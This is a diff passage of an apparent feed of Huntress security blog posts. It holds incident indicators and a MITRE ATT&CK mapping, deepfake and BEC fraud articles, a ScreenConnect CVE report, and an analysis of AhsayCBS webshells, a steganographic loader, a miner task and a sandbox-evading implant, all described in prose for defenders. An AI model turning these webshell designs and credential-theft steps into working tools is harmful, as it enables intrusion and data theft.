+User agent of 72 of the 92 webshell requests and both kit lure opens. Also sent by 46 other addresses in the same logs, so use it only in combination.
+
+Mozilla/5.0 (Knoppix; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+
+Sent by the scan address and the login address, and by no other address in the two days of logs.
+
+Mozilla/5.0 (Kubuntu; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36
+
+Same as above: sent by scan address and login address only.
+
+/edge-metrics/run
+
+Webshell route registered by the fake module.
+
+Probe_a1b2c3.php
+
+SHA256: c59053319aa771d12b186486c2014d0516992d57dde903623a21e48a2d0e2f02
+
+One-line PHP probe, 117 bytes, served from the kit directory.
+
+Index.php
+
+SHA256: 5f884c17de8b35d43626732767e912896fc6f6262321f8ae216ebe01dc487d53
+
+Malicious file fetched by the staging server
+
+.htaccess
+
+SHA256: bf6f3687b89cf84e394fe74b924f9768a371077ccce650b97a58b6b8cb08eade
+
+Malicious file fetched by the staging server
+
+EdgeMetricsController.php
+
+SHA256: 1a4ab343954ecb51d7509eaa3fa9376fb1f1a7ed0a33b1fc45a5e73b915df79d
+
+Webshell disguised as controller for collection metrics module
+
+edge_metrics.tar.gz
+
+SHA256: a61428195b6b9e90cdcd586350600b467973b535ced738757a6639b06cc01c40
+
+The archived module file downloaded by the attacker.
+
+Svc-relay-7b3e91
+
+SHA256: f0b769a379e487937ad3d2304c6bef488e8c21d2d386e877c01bc380f3d833a4
+
+Go tunnel client containing Chisel strings
+
+svc-diag-4c8d2f.py
+
+SHA256: 6907dbbc7a205bc5b8ca336a58881b563de762a818d995bb72fdd7891a268e39
+
+Python TCP port scanner
+
+Svc-out-4c8d2f.log
+
+Svc-out-5d1a77.log
+
+svc-out-9be2c1.log
+
+Scanner output files in /home/ubuntu.
+
+/docshare-8f31c2/
+
+Directory holding the phishing kit (index.php, .htaccess, probe_a1b2c3.php) and a hidden .d folder with ev.jsonl.
+
+MITRE ATT&CK Mapping
+
+Tactic
+
+Technique
+
+Descrption
+
+Reconnaissance
+
+Active Scanning: Vulnerability Scanning (T1595.002)
+
+Staging IP sent 14,197 requests for 5,000+ paths with 911 user agents, probing WordPress, Drupal, Jenkins, JBoss, and Axis
+
+Reconnaissance
+
+Active Scanning: Wordlist Scanning (T1595.003)
+
+Attacker IPs requested Drupal core files and module .info.yml files to fingerprint installed modules and versions
+
+Initial Access
+
+Valid Accounts (T1078)
+
+Logged into Drupal with valid administrator credentials (303 redirect after three failed attempts); source of the credential unknown
+
+Execution
+
+Command and Scripting Interpreter: Unix Shell (T1059.004)
+
+Webshell passed the c URL parameter to shell_exec, spawning sh -c ""<command> 2>&1"" under the ubuntu worker account
+
+Execution
+
+Command and Scripting Interpreter: Python (T1059.006)
+
+python3 asyncio TCP connect scanner (svc-diag-4c8d2f.py) run against internal ranges
+
+Persistence
+
+Server Software Component: Web Shell (T1505.003)
+
+Installed a fake edge_metrics Drupal module whose EdgeMetricsController.php controller turns URL parameters into shell commands, no auth required
+
+Privilege Escalation
+
+Abuse Elevation Control Mechanism: Sudo and Sudo Caching (T1548.003)
+
+Ran sudo -n -l to enumerate rights; 37 of 92 commands used sudo, including sudo curl
+
+Stealth
+
+Masquerading: Match Legitimate Name or Location (T1036.005)
+
+Malicious module disguised as ""lightweight edge metric collection""; chisel renamed svc-relay-7b3e91, scanner svc-diag-*, phishing dir /docshare-8f31c2
+
+Stealth
+
+Hide Artifacts: Hidden Files and Directories (T1564.001)
+
+Created a hidden, world-writable log folder .d for the phishing capture log (ev.jsonl)
+
+Defense Evasion
+
+Impair Defenses: Disable or Modify Tools (T1562.001)
+
+Read the endpoint security agent's configuration and state files
+
+Credential Access
+
+Unsecured Credentials: Credentials in Files (T1552.001)
+
+Read settings.php, a MySQL password file, and AKIA key searches across /etc, /home, /root, /opt, /srv, and config files
+
+Credential Access
+
+Unsecured Credentials: Bash History (T1552.003)
+
+Extracted unique IPs from shell history and searched it for ssh, scp, rsync, sftp, mysql -h, mongo, redis
+
+Credential Access
+
+Unsecured Credentials: Cloud Instance Metadata API (T1552.005)
+
+Queried the AWS IMDS for instance ID, role name, identity document, user data, and the role's security credentials via session token
+
+Credential Access
+
+Brute Force / Credential use against DB (T1110 / T1078)
+
+Two login attempts to an internal database host as different admin accounts, one with a command-line password and one via MYSQL_PWD
+
+Credential Access
+
+Phishing: Spearphishing Link (AiTM) (T1566.002)
+
+Deployed an 88-line M365 adversary-in-the-middle proxy on the victim's own domain to relay Microsoft sign-in and capture auth codes/tokens
+
+Credential Access
+
+Steal Application Access Token (T1528)
+
+Kit crafts an authorization URL with Office first-party client ID d3590ed6-... and captures the one-time auth code from the rewritten redirect
+
+Discovery
+
+System Information Discovery (T1082)
+
+Ran id, uname -a, listed web roots, dumped PID 1's environment
+
+Discovery
+
+Network Service Discovery (T1046)
+
+Python scanner swept internal /20 and /16 ranges for Kerberos, LDAP, SMB, RDP, WinRM, SSH, and database/cache ports
+
+Discovery
+
+Cloud Infrastructure Discovery (T1580)
+
+Enumerated AWS instance metadata (instance ID, attached role, identity document)
+
+Collection
+
+Data from Information Repositories (T1213)
+
+Queried Drupal config and key_value tables for names containing secret, OAuth, Azure, SAML, OpenID using the site's own DB account
+
+Command and Control
+
+Ingress Tool Transfer (T1105)
+
+Downloaded the Chisel tunnel binary, the Python scanner, the probe, and the phishing kit from the staging server on port 39101
+
+Command and Control
+
+Protocol Tunneling (T1572)
+
+Started chisel as a client with a reverse SOCKS proxy back to the staging server on port 39102
+
+Command and Control
+
+Proxy: Internal/External Proxy (T1090)
+
+AiTM kit acts as a transparent relay to Microsoft's sign-in host; 13 IPs (a rotating pool) polled /k/<secret>/dump ~every 17 seconds
+
+Collection
+
+Adversary-in-the-Middle (T1557)
+
+Kit strips cookie domain attributes and CSP/HSTS/X-Frame-Options headers and injects script to route fetch/XHR/form traffic through itself
+
+Credential Access
+
+Input Capture: Web Portal Capture (T1056.003)
+
+Kit logs sign-in request bodies, cookies, and token-call replies to .d/ev.jsonl"
+23e779ed6eb7,23e779ed6eb7,2026-12-09 05:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,AI Security; Email and Collaboration Security; Identity Security Posture Management; Data Security Posture Management,Article,"43 Deepfake Fraud Statistics for 2027: Fake Faces, Real Fraud | Huntress",https://www.huntress.com/blog/deepfake-fraud-statistics,"Recent deepfake statistics show these calls are on the rise, but the fake voice is just a new way to launch the same old attacks, such as account takeovers","A client's project lead calls your help desk, saying they're locked out of the shared portal. They know the project name, your account manager's name, and last week's invoice number. You'd probably believe them and offer to help them regain access.
+
+But with voice-cloning tools just a few clicks away, that caller could easily be a deepfake. An attacker could copy the project lead's voice from a 30-second webinar clip and pull the rest of the details from a compromised inbox. Recent deepfake statistics show these calls are on the rise, but the fake voice is just a new way to launch the same old attacks, such as account takeovers. That's why the Huntress Tragic Quadrant report files deepfakes under ""overhyped, for now.""
+
+""No matter how much someone sounds like your client or your boss, it never hurts to verify first,"" says James O'Leary, Senior Product Marketing Manager at Huntress. ""Verify the request through a different channel. Call them back on a number you already have on file or email them directly. The real person won't mind the extra minute, and a deepfake can't get past it.""
+
+These deepfake fraud statistics show where these attacks are landing, what they cost, and which checks hold up.
+
+Key deepfake statistics
+
+Deepfakes make plenty of headlines, but if you haven't faced one, it's hard to know how worried to be. Recent data shows they're becoming more common, especially on calls, but they're still just one tactic among many that attackers use. (For the bigger picture, see our roundup of social engineering statistics.)
+
+Here's what Gartner, IBM, the World Economic Forum, and our own Huntress data show about deepfake fraud:
+
+Logins with a shady footprint accounted for 37% of the identity threats Huntress tracked in 2025, often the first step before business email compromise and other impersonation-driven fraud. (Huntress 2026 Cyber Threat Report)
+
+Huntress's own recruiting team flagged 23.2% of applicants as a fraud risk between September and November 2025, using its applicant screening and fraud detection tool, Endorsed. (Huntress blog)
+
+About 4 in 10 CISOs (41%) reported at least one deepfake-enabled social engineering incident during an employee audio call in the past 12 months, and 36% reported one on a video call. (Gartner)
+
+Email is still the bigger channel, with 79% of those same CISOs dealing with at least one phishing, spearphishing, or business email compromise incident in the same window. (Gartner)
+
+AI-driven attacks jumped 56% worldwide over the past year. (IBM Cost of a Data Breach Report 2026)
+
+Deepfake impersonation made up 45% of AI-enabled attacks in IBM's data, ahead of AI-enabled malware (19%) and phishing campaigns (17%). (IBM)
+
+More than 1 in 4 organizations worldwide reported an AI-generated attack, with 22% of affected organizations in the UK. (IBM)
+
+73% of respondents in the World Economic Forum's 2026 survey said they, or someone in their network, were personally affected by cyber-enabled fraud in 2025. (World Economic Forum)
+
+CEOs now rank cyber-enabled fraud as their top cyber concern, ahead of ransomware. (World Economic Forum)
+
+87% of respondents named AI-related vulnerabilities as the fastest-growing cyber risk of 2025. (World Economic Forum)
+
+Deepfake fraud and crime statistics
+
+Deepfake fraud is hard to put a price on, because many victims never report it, and some don't realize AI was involved at all. The numbers below come from FBI data that includes only complaints mentioning AI, and from Surfshark's tally of publicly reported cases. Neither one captures unreported cases, so the real losses are likely higher.
+
+Even if we don't know exactly how many people deepfakes have hit, the data shows where deepfakes do the most damage. One area is business email compromise (BEC), where a cloned voice on a follow-up call can make a fake payment request feel legitimate. The other is deepfake scams built around fake investments and romance scams, where a convincing face can keep a victim paying for months.
+
+The FBI's Internet Crime Complaint Center (IC3) logged 22,364 complaints that mentioned AI in 2025, with adjusted losses of about $893 million. It's the first time the annual report has included a dedicated AI section. (FBI IC3 2025 Internet Crime Report)
+
+Total reported losses to IC3 topped $20.8 billion across more than 1 million complaints in 2025, a 26% jump from 2024. (FBI IC3)
+
+Business email compromise cost victims about $3.05 billion across 24,768 complaints in 2025, up from $2.77 billion the year before. (FBI IC3)
+
+Businesses reported more than $30 million in BEC losses that involved AI. (FBI IC3)
+
+Investment scams with a reported AI link cost victims more than $632 million, even as total investment scam losses topped $8 billion. The FBI notes that many victims likely don't realize how much AI was involved. (FBI IC3)
+
+AI model inversion attacks averaged about $6 million each in IBM's 2026 data. (IBM)
+
+Surfshark's tally of publicly documented deepfake fraud losses reached $3.91 billion through the third quarter of 2026. (Surfshark)
+
+Of that total, $2.52 billion landed in 2025 alone, with another $972 million in the first three quarters of 2026. (Surfshark)
+
+Fake investment endorsements from celebrities and public figures drove 45% of documented losses ($1.75 billion), while corporate fraud, such as executive impersonation, made up 14% ($545 million). (Surfshark)
+
+The US took the biggest hit at $705 million, followed by Indonesia ($615 million) and Malaysia ($513 million). (Surfshark)
+
+Deepfake voice scams and vishing statistics
+
+Your team has probably been trained to question a suspicious email or text, but that gets harder when there's a voice attached. A familiar voice can add urgency and lower your guard, even when something about the request seems off.
+
+Attackers know this, so they use vishing and voice cloning scams to back up requests that might not hold up in writing. An email asking to change a vendor's bank details might raise a flag on its own, but a follow-up call from someone who sounds exactly like your CFO can quiet that doubt fast. That's the heart of deepfake phishing, using a voice you trust to make an odd request feel safe.
+
+58% of CISOs reported at least one vishing or smishing incident in the past 12 months. (Gartner)
+
+Phone-centric social attacks, including calls, texts, and callback-focused emails, succeeded more often than traditional email phishing in Verizon's data, with a median success rate roughly 40% higher. (Verizon 2026 DBIR)
+
+About 41% of social engineering breaches in the Verizon Data Breach Investigations Report (DBIR) involved channels other than email. (Verizon 2026 DBIR)
+
+Victims reported losing more than $5 million to ""distress"" scams in 2025, where a cloned voice mimics a loved one in trouble. (FBI IC3)
+
+Confidence and romance scams with a likely AI link cost victims more than $19 million in 2025. (FBI IC3)
+
+Deepfake impersonation and hiring fraud statistics
+
+Impersonation works because people want to help someone they know or respect, whether an attacker poses as your boss or a government agency. Deepfakes make that trust easier to fake by giving attackers a face and a voice to borrow.
+
+Hiring is where this gets especially risky. If a fake candidate makes it through a video interview and gets hired, they could end up with a login to your systems, and that access is often what they were after. Our own recruiting team has run into enough fake job applicants that we treat AI-enhanced candidate fraud as a security problem as much as an HR one.
+
+People filed more than 1 million imposter scam reports with the Federal Trade Commission (FTC) in 2025, and reported losses reached $3.5 billion. (FTC)
+
+Business impersonators accounted for nearly $1 billion of those losses, and government impersonators for about $920 million. (FTC)
+
+Consumers reported $15.9 billion in total fraud losses to the FTC in 2025, up from more than $12 billion the year before. (FTC)
+
+Victims reported almost $13 million in losses to AI-involved employment scams, including voice spoofing and voice deepfakes during online interviews. The FBI says the goal often favors access to private networks over a quick payout. (FBI IC3)
+
+17% of hiring managers say they've run into candidates using deepfake technology during the hiring process. (Resume Genius)
+
+Only 19% of hiring managers are extremely confident their current process would catch a fraudulent applicant. (Checkr)
+
+Deepfake identity theft and biometric fraud statistics
+
+If you've opened a bank account or set up a new app lately, you've probably held your ID up to a camera and snapped a selfie. Identity verification companies like Entrust and Sumsub run those checks at a massive scale and are often the first to see how attackers fake them. Their data offers an early look at the kinds of fake IDs, selfies, and videos that can end up targeting your own accounts.
+
+A faked identity is often just the way in, though. Once attackers get past verification, they often move on to account takeover, the same kind of shady login behind 37% of the identity threats Huntress tracked in 2025. Huntress Managed ITDR watches for those logins 24/7, so a stolen identity doesn't turn into a compromised account.
+
+Deepfakes were behind one in five biometric fraud attempts in Entrust's data, drawn from more than one billion identity verifications across 195 countries. (Entrust 2026 Identity Fraud Report)
+
+Deepfaked selfies climbed 58% in 2025. (Entrust)
+
+Injection attacks, in which fake video is fed straight into a verification system, bypassing the camera, rose 40% year over year. (Entrust)
+
+Digital forgeries made up 35% of document fraud attempts in Entrust's data, compared with 47% for physical counterfeits. (Entrust)
+
+Sumsub saw ""sophisticated"" fraud, meaning multi-step, coordinated attacks, jump 180% worldwide in 2025. (Sumsub Identity Fraud Report 2025-2026)
+
+Deepfake attempts rose 96% in France, 94% in the UK, 84% in Spain, and 53% in Germany. (Sumsub)
+
+Identity fraud attempts against professional services firms rose 232%. (Sumsub)
+
+AI tools such as ChatGPT and Gemini were behind 2% of the falsified documents Sumsub processed globally. (Sumsub)
+
+72% of EU companies expect more sophisticated attacks using AI, particularly deepfakes and AI-generated identity documents. (Sumsub)
+
+Deepfake detection statistics
+
+As deepfakes become more convincing, spotting one by sight keeps getting harder. Gartner says AI is weakening the usual detection cues, and even viral tricks like the three-finger test are already being beaten by newer real-time tools.
+
+So it's safer to assume anyone on your team could be cloned. ""The scary part about deepfake calls isn't the technology,"" says James. ""It's that the people on the receiving end have no reliable way to push back. That's a system problem, not a people problem.""
+
+Our deepfake detection guide covers the warning signs to watch for and how to verify urgent requests, no matter who they seem to come from.
+
+The human element was involved in 62% of breaches in Verizon's 2026 report, up from 60% the year before. (Verizon 2026 DBIR)
+
+Organizations that used AI and automation extensively in security operations cut average breach costs by about $1.93 million. (IBM)
+
+Only 32% of UK organizations reported extensive use of AI and automation in security operations, even as more attackers use the same tech to scale. (IBM)
+
+Strengthen your defenses against deepfake fraud
+
+These deepfake fraud statistics show that while attackers have better tools, the core attacks and the defenses that stop them haven't changed. A quick callback or MFA check still works, no matter how real the voice sounds.
+
+For a closer look at how attackers are using AI to sharpen these deepfake scams, check out our guide to AI phishing. And since those habits only work if your whole team follows them, social engineering awareness training matters as much as any tool.
+
+Huntress Managed SAT trains your team to pause and verify, even when the voice sounds right. The Deepfake Episode Generator lets you create a custom episode including a deepfake of a trusted colleague to show how convincing these threats can be, while deepfake ""Fake Meet"" phishing scenarios help you identify and upskill those who are likely to fall for these threats in the real world.
+
+Huntress Managed ITDR watches your identities 24/7 and flags the suspicious logins that usually follow.
+
+FAQ
+
+How common is deepfake fraud?
+
+Deepfake fraud is still much less common than the attacks covered in our phishing attack statistics, but it's growing fast. In Gartner's 2026 survey, 41% of CISOs reported at least one deepfake on an employee audio call in the past year, and the FBI logged more than 22,000 AI-related fraud complaints in 2025. Because many victims never report these scams, deepfake fraud statistics likely underestimate how often they happen.
+
+How many deepfakes are there?
+
+No one can count every deepfake, since free tools let anyone make one in minutes. The best measure is documented cases, and Surfshark tracked 2,430 publicly reported deepfake incidents across 114 countries between 2020 and late 2026. Nearly 90% of incidents happened from 2024 on.
+
+What are the top 5 fraud trends to expect in 2027?
+
+Expect fraud in 2027 to be more targeted and automated. Sumsub predicts fewer but more damaging attacks, AI agents capable of running deepfake scams from start to finish, and fraud-as-a-service kits that make it easy to deploy fake identities at scale. Gartner warns that attackers will keep combining email, voice, and video in a single impersonation attempt. It also predicts that one in four candidate profiles worldwide will be fake by 2028.
+
+How can a business protect itself from deepfake fraud?
+
+The most reliable protection against deepfake fraud is to verify sensitive requests through a separate channel rather than relying on employees to spot a fake.
+
+Before anyone resets credentials, changes payment details, or grants access, require a callback to a number already on file or sign-off from a second approver, and protect those workflows with phishing-resistant MFA.
+
+To round out your deepfake cybersecurity plan, Huntress Managed SAT trains your team to make verifying first a habit, even against deepfake phishing, and Huntress Managed ITDR monitors identities 24/7 to catch anything that still slips through.
+
+Are deepfakes now illegal?
+
+Making a deepfake isn't illegal in most places, but using one to commit fraud is. The federal TAKE IT DOWN Act also criminalizes publishing nonconsensual intimate deepfakes, and 46 states have passed deepfake laws since 2022, mostly covering sexual content, elections, and fraud."
 0d6767559e33,0d6767559e33,2026-12-08 16:00 UTC,General Security News,Huntress,Huntress Blog,Identity Security Posture Management; Email and Collaboration Security,Article,The MSP Playbook for the Huntress Tragic Quadrant,https://www.huntress.com/blog/msp-tragic-quadrant-playbook,"When the business stops operating In November, attackers used ScreenConnect's own Run Command feature to install rogue ScreenConnect clients on at least 288 endpoints across 48...","You've probably had this QBR with a client. You walk through common threats like rogue tools and risky sign-ins. The business owner hears a line item, and the answer is a polite request to revisit it next quarter. The ""no"" usually comes from a missing translation. Nobody has turned the threat into something they can weigh against business outcomes.
 
 This blog shows MSPs how to make that translation, starting with the Huntress Tragic Quadrant and working through two examples drawn from real-world incidents.
@@ -1953,7 +2908,6 @@ Watch what normally runs in your environment before you enforce anything, then c
 Look at your network from the outside. Find which ports and services are exposed to the internet, and decide which need tighter protection, such as a hardened firewall policy.
 
 Watch the full livestream, ""Inside the Incident: What Happens When Our SOC Calls"", to learn what good SOC support at 2am looks like."
-a4a34ee807a5,a4a34ee807a5,2026-11-18 08:00 UTC,General Security News,Huntress,Google News: Deloitte,N/A,Article,Huntress Named to the 2026 Deloitte Technology Fast 500,https://news.google.com/rss/articles/CBMid0FVX3lxTE9JUWRmN28xWjJMVzNuck5XT3JUVmc1bTVadWc1ZzdfVUFqLUF6bjJNaDN6ZVZ2MDJKUVVna1laN3hHeGRCWFRVMFlBWkNoQ05mV01FUVd6ekJGaG5ZNzllYWJxV1ktTzFIWlBkWHhybmFhcktWY3BN?oc=5,,
 714f06e2952b,714f06e2952b,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Email and Collaboration Security; Identity Security Posture Management,Article,What Business Email Compromise (BEC) Looks Like & How to Catch It,https://www.huntress.com/blog/what-bec-looks-like,"6% of Identity Threat Detection and Response (ITDR) signals so far in 2026, according to the Huntress Tragic Quadrant, our ranking of the top attacker techniques by impact","If you're looking for a history lesson on your company's finances, start in your inbox, where you might find invoices and vendor details, along with the renewal haggling that shows exactly what you pay and to whom.
 
 Cybercriminals can be history buffs too. Digging through old email threads shows them exactly who to impersonate and how money actually moves. In 2025 alone, the FBI logged more than $20.8 billion in cybercrime losses, with roughly $3 billion tied to business email compromise (BEC), second only to investment fraud.
@@ -2017,6 +2971,7 @@ Managed Security Awareness Training (SAT) helps your people recognize when to pa
 Figure 3: Example of BEC activity flagged by ITDR
 
 The most dangerous BEC email looks exactly like the one you were expecting. Start defending your identities against BEC today with a free trial of Huntress Managed ITDR."
+a4a34ee807a5,a4a34ee807a5,2026-11-18 08:00 UTC,General Security News,Huntress,Google News: Deloitte,N/A,Article,Huntress Named to the 2026 Deloitte Technology Fast 500,https://news.google.com/rss/articles/CBMid0FVX3lxTE9JUWRmN28xWjJMVzNuck5XT3JUVmc1bTVadWc1ZzdfVUFqLUF6bjJNaDN6ZVZ2MDJKUVVna1laN3hHeGRCWFRVMFlBWkNoQ05mV01FUVd6ekJGaG5ZNzllYWJxV1ktTzFIWlBkWHhybmFhcktWY3BN?oc=5,,
 2282b1ac0cd8,890ee50f8873,2026-11-16 18:00 UTC,Vulnerabilities & Patching,Huntress,Huntress Blog,File Security; Vulnerability Management; Endpoint Security,Article,CVE-2026-84869 in ScreenConnect Exploited to Run Malicious Files on MSP Technician Accounts,https://www.huntress.com/blog/cve-2026-84869-screenconnect-technician-exploitation,"The malware, called SCKit, appears to be leveraging a vulnerable third-party extension on the server side of ScreenConnect and not directly exploiting CVE-2026-84869, but...","What Is CVE-2026-84869?
 
 ConnectWise disclosed CVE-2026-84869 on September 8, 2026, with a CVSS score of 9.9, and CISA added the CVE to its Known Exploited Vulnerabilities catalog on September 11. ConnectWise's advisory stated that in both Support and Access sessions, a guest could trigger file-transfer actions that the technician's host client processed without authorization or confirmation, including running the file with elevated rights. ConnectWise listed 26.6.5 as the fixed version for host clients and Access agents, and recommended removing the TransferFiles permission as an interim mitigation.
@@ -3850,537 +4805,3 @@ Next Steps
 Huntress is actively investigating this incident and we are communicating with our potentially vulnerable customers to share updates as they become available. Please check this blog for further updates as we learn more information.
 
 You can also get further updates from N-able at: https://uptime.n-able.com/event/202561/"
-8c94f14028a7,8c94f14028a7,2026-11-09 14:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,File Security; Threat Intelligence; Vulnerability Management; Identity Security Posture Management,Article,"Inside an AhsayCBS Intrusion: Hidden Webshells, a CryptoMiner, and a C2 Implant",https://www.huntress.com/blog/ahsaycbs-webshells,"Background In early October, Huntress began seeing threat actors exploit two flaws in AhsayCBS, the management console for Ahsay's backup software: CVE-2026-105133, an...","Background
-
-In early October, Huntress began seeing threat actors exploit two flaws in AhsayCBS, the management console for Ahsay's backup software: CVE-2026-105133, an authentication bypass, and CVE-2026-105134, unauthenticated remote code execution as SYSTEM through /rps/api/json/UpdateReceivers.do. Our original blog post covered the first wave: webshells, an XMRig miner dressed up as Microsoft Edge, and a script that hid the miner from Task Manager. Ahsay has since released hotfixes (10.3.4.45 for v10, and 9.15.2.70 for v7 through v9), and we verified that 10.3.4.45 blocks the entry point we saw.
-
-The impacted organization's servers in this post were exploited between October 8 and October 11, 2026, which was before Ahsay released its hotfixes. During our investigation into the attack, we analyzed webshells, loaders, and an implant that the threat actor used during the attack.
-
-This activity matches the campaign in our first post. We tied it to AhsayCBS exploitation because the webshells sat inside AhsayCBS's own web directories, the AhsayCBS access logs show an exploit source address that is listed in that post, and one of the servers also held files matching that post's indicators.
-
-When organizations apply hotfixes, it mitigates the issue moving forward, but if a compromise has already happened it does not remove files an actor has already planted. If your AhsayCBS servers were exposed before patching, it's worth searching your environment for the artifacts in this post.
-
-What we found, at a glance
-
-Our initial report described incidents that involved a quick smash and grab: a webshell or a few commands, then a miner. However, this incident reflects a much larger intrusion with more patience; the operator planted shells in several places, ran two different miners, staged tunneling tools, and installed a custom implant, all on servers whose job is to hold backups. The rest of this post takes apart the pieces one at a time.
-
-Figure 1: An overview of what the operator left on the exploited servers
-
-Webshells, in several flavors
-
-Overall, we saw five webshell families during our investigation (seen in the table below), all with varying parameters and characteristics.
-
-One of the most common webshells we found in this environment was small in size: it compared a hardcoded key in the p parameter against its own copy and returned a plain 404 if the key is wrong, so a scanner that does not know the key would see an empty page. With the right key, the c parameter would be passed to cmd.exe /c and the output would come back Base64-encoded.
-
-The second webshell family included w and d parameters, which were designed to write Base64-decoded bytes to any path the service account can reach and make it easy to drop more tools. Every file carried its own key (always 12 hex characters followed by a capital P).
-
-The third family looked completely different, and included files named status_ followed by six random letters. These shells used auth, cmd, del, and rm parameters: they were designed to run commands, recursively delete any path they are given, and delete themselves. To the latter point, defenders should keep in mind that the shell can delete itself after use, so not finding the file on disk does not prove it was never present.
-
-A smaller variant of this family, named st_ followed by six random letters, drops the authentication and the delete function. It takes c with no authentication at all, plus a get=env parameter that prints the application home, the Catalina base, the operating system and the temp directory, and an rm=1 parameter that deletes the file.
-
-Family
-
-Parameters and behavior
-
-Keyed command shell
-
-p key (a wrong key returns 404), c command run through cmd.exe /c, output Base64-encoded. a and b return a sum, which works as a quick liveness check.
-
-Keyed shell with file write
-
-Same as above, plus w (path) and d (Base64 data) to write a file.
-
-status_ / st_ shells
-
-auth secret, cmd command, del path (recursive delete), rm=1 (self-delete). Secrets seen include 32-character hex strings and simple passwords.
-
-nsmind.jsp
-
-Signed API with exec, cd, upload and download actions, described below.
-
-AhsayCBS.jsp
-
-Loader for an encrypted payload hidden in a PNG, described below.
-
-The folder locations where we found these webshells gave us further insight into how the attack might vary across operating systems. The impacted servers here ran Windows: however, the exploit also attempted Linux-style installation paths, suggesting the exploit was not tailored to one operating system.
-
-In addition to webapps\cbs and webapps\rps in the real install, we found copies in directories matching Linux-style paths, including /opt/AhsayCBS, /usr/local/AhsayCBS, and /home/ahsay/AhsayCBS. On one of the affected Windows servers, these appeared as folders under C:\opt, C:\usr, and C:\home, with a staging folder, C:\ahsay_tf, holding another copy. That suggests the exploit was not designed for a specific operating system or install path, and simply tried every likely location.
-
-The copies outside the live install were not served by the web application, so they probably cannot be used as shells on Windows, but they are a reliable tell. Several shells also sat in random six-character folders, each containing its own app, conf, and webapps\cbs subfolders. These imitate the structure of an AhsayCBS install, but none of the components are part of the real application. Some of those folders held empty pb_ marker files in the conf folder, and folders named ahsay_poc_*, ahsay_tf, ahsay_th and ahsay_t0 showed up in Program Files.
-
-Figure 2: Shell locations on a Windows host: the live install, and the Linux-style paths the exploit also tries
-
-A webshell that hides inside an image
-
-One of the webshell families, AhsayCBS.jsp (in webapps\rps), was disguised as an image-preview service: it was designed to extract encrypted code from uploaded PNGs and run it in memory while making its traffic resemble ordinary image requests.
-
-The webshell's disguise as an internal image preview service even extended down to a comment block describing a watermark endpoint. The webshell used only JSP implicit objects and fully qualified class names, meaning it would compile on any servlet container and on Java Development Kit (JDK) 6 and later.
-
-On the sample we saw, the webshell was designed to work as follows:
-
-First, the operator POSTs a PNG.
-
-Then the page reads the least-significant bit of each pixel's red, green and blue values, one pixel at a time.
-
-It strings those bits together and packs them into bytes, with the first bit read becoming the most significant bit of each byte.
-
-That rebuilds a four-byte big-endian length followed by that many bytes of payload, which it then decrypts with AES.
-
-The key is hardcoded, and the cipher is Java's default AES transformation (translating to ECB mode with PKCS5 padding).
-
-On the first request, the decrypted bytes are loaded as a Java class through a small custom ClassLoader and stored in the application context under the attribute name QuCh, and the page answers with its built-in cover image. On later requests, it creates an instance of that class, hands it the request, an output buffer and the decrypted data through calls to equals(), and calls toString() to run it. Whatever the class produces is encrypted again and written into a new PNG.
-
-Passing arguments through equals() is a convention used by some open-source in-memory webshell frameworks, though we have not tied this one to a specific framework. The practical effect is that the functionality arrives per request and lives in memory. The access log showed what looked like image traffic, and there was no c or p parameter to search for. We analyzed the loader, not the class it receives, so we cannot confirm what the operator actually ran through it.
-
-Figure 3: How AhsayCBS.jsp turns an uploaded image into running code
-
-A webshell with a signed API
-
-Not every shell was a one-liner. nsmind.jsp, also in webapps\rps, behaved like a small remote administration service.
-
-In the sample we saw, every request must carry an X-Auth-Token header that matches a hardcoded API key, plus X-Timestamp, X-Nonce and an X-Signature header holding an HMAC-SHA256 of the request parameters. The timestamp has to be within five minutes of the server's clock, and each nonce is stored in the application context so a captured request cannot be replayed. A request that fails any check gets a short JSON error, so the page behaves like an ordinary API that rejects unauthenticated callers.
-
-Behind the checks, the action parameter selects exec, cd, upload or download. exec runs the command through cmd.exe /c (after chcp 65001, so output comes back as UTF-8) and tracks the working directory between calls, so the operator gets a persistent shell. upload and download move files in chunks using an offset parameter, with a limit of 4 GB per file, which means a large file can be pulled off the server through many small requests.
-
-On a server that holds backups, this download action is the part to worry about: it is a ready-made exfiltration channel that looks like normal API traffic. We did not see logs showing download in use, so we cannot say what, if anything, was taken.
-
-The files also showed the operator iterating. In the same rps folder we found three timestamp-named folders, each holding a single copy of a shell. The oldest held the simple cmd, del and rm shell described above, and the two newer ones contained nsmind.jsp, which suggested the operator upgraded from a basic shell to this tool. We also found byte-identical copies of nsmind.jsp and AhsayCBS.jsp on two of the servers, which pointed to one operator or one script working across hosts.
-
-A second miner, with its own persistence
-
-The Edge-themed miner analyzed in our initial blog was not the only one: we also found another miner in our follow-up investigation.
-
-The XMRig miner we observed (kvm-agent.exe) is configured like a standard XMRig build: donate level 0, MSR access enabled (the same capability the WinRing0 driver in the first post provides), and TLS connections on port 443 to SupportXMR pools. The wallet and password differed from the Kryptex pool and user listed in the first post, making us believe this was a separate miner and not a second copy of the first. We found the same file, with the same hash, on two servers, and the task on both was created the same night and edited within seconds of each other, which again points to one operator or one script working across hosts.
-
-During our analysis, we found a scheduled task named kvm running as SYSTEM every minute. Its command used a tasklist to check whether kvm-agent.exe was running and, if it wasn't, it would start it from C:\Windows\SysWOW64\kvm-agent. This means that if the miner was killed, it would be back up and running within a minute. The task's start time was set well before the intrusion (making it look older than it was in task listings).
-
-Figure 4: The kvm scheduled task (start time elided)
-
-A Python implant that only runs where it was staged
-
-The most interesting file we pulled was main.py, which sits in an embedded Python distribution under the SYSTEM profile and is started from a Run key through explorer.exe. The script is only a wrapper: Base64, then lzma, then a marshaled Python code object that it passes to exec. Decoding it without running it shows that the code was compiled from a file called heap_shellcode_runner_bound_weaponized.py.
-
-The code computes the SHA-256 of the host's MachineGuid and looks for a file with that name next to main.py. Based on the bytecode, if the marker file is missing, the script exits. That would keep the implant from running in a sandbox or on an analyst's machine, because the marker only exists on the host it was provisioned for. We did not find a marker file in the folder we collected, so either it was not part of what we pulled or it was removed. If the marker is present, the script copies a 673 KB blob into an executable heap (HeapCreate, HeapAlloc, RtlMoveMemory) and starts it on a new thread with CreateThread.
-
-Figure 5: The implant's execution flow, reconstructed from static analysis
-
